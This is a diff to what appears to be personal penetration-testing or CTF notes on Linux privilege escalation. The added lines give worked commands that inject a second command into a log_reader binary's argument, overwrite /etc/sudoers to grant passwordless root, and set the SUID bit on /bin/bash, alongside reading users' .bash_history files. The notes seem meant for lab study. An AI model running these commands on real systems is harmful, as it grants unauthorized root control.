@@ -336,12 +336,21 @@ find /home -name .bash_history -exec cat {} \;
 try su to switch user to root:   `su root`,   `su` 
 try `timeout 20 ./pspy64 -i 1000`
  
-Abuse some tools to implement `add'<username> ALL=(ALL) NOPASSWD: ALL'> /etc/sudoers `
+Abuse some tools to implement `'<username> ALL=(ALL) NOPASSWD: ALL'> /etc/sudoers ` or `chmod u+s /bin/bash`
 ```
-e.g.1:   /usr/local/bin/log_reader "1.log&&echo 'observer ALL=(ALL) NOPASSWD: ALL' > /etc/sudoers"
-e.g.2:   
+- Case1:   
+/usr/local/bin/log_reader "1.log&&echo 'observer ALL=(root) NOPASSWD: ALL' > /etc/sudoers"
+sudo bash
+
+- Case2:   
 echo "matryoshka ALL=(ALL) NOPASSWD: ALL" >  images/sudoers.jpg
 sudo ./image_tool -b images/sudoers.jpg /etc/sudoers
+sudo bash
+
+- Case3:
+/usr/local/bin/log_reader "1.log;chmod u+s /bin/bash"
+/bin/bash -p
+
 ```
   
 ## PE for windows standalone
